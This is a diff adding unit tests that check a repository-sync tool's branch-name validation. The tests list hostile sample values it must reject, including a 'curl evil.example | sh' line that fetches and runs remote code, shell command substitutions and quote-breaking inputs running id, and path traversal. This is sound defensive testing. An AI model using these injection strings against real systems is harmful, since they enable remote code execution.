@@ -111,6 +111,44 @@ class ResolveFilesTest(unittest.TestCase):
         self.assertEqual(with_hook[0][0], MODULE.SETTINGS_WITH_HOOKS)
 
 
+class ResolveBranchSettingsTest(unittest.TestCase):
+    def resolve(self, config, default_branch="main"):
+        return MODULE.resolve_branch_settings("acme/api", config, default_branch)
+
+    def test_uses_defaults_without_config(self):
+        self.assertEqual(self.resolve(None), ("harness-sync/", "main"))
+        self.assertEqual(self.resolve({}), ("harness-sync/", "main"))
+
+    def test_accepts_common_branch_settings(self):
+        for prefix, base in [("update/", "develop"), ("update", "release/v1.2"), ("harness-sync/", "feature/add-login_2")]:
+            self.assertEqual(self.resolve({"branch_prefix": prefix, "base_branch": base}), (prefix, base))
+
+    def test_rejects_unsafe_base_branch(self):
+        for base in [
+            'main"; curl evil.example | sh; echo "',
+            "main'; id; echo '",
+            "main$(id)",
+            "main`id`",
+            "main\n  - repos: other/repo",
+            "../../other",
+            "/main",
+            "main/",
+            "feature//x",
+            "-main",
+            "main.lock",
+            "",
+            123,
+            None,
+        ]:
+            with self.subTest(base=base), self.assertRaisesRegex(MODULE.ConfigFetchError, "base_branch"):
+                self.resolve({"base_branch": base})
+
+    def test_rejects_unsafe_branch_prefix(self):
+        for prefix in ['x"); id; echo ("', "a b/", "$(id)/", "../", "-x/", "", ["a"]]:
+            with self.subTest(prefix=prefix), self.assertRaisesRegex(MODULE.ConfigFetchError, "branch_prefix"):
+                self.resolve({"branch_prefix": prefix})
+
+
 class BuildSyncConfigTest(unittest.TestCase):
     def test_prefixes_source_but_not_destination(self):
         config = MODULE.build_sync_config("acme/api", [(".claude/skills/a/", ".claude/skills/a/")], "develop", "harness/")
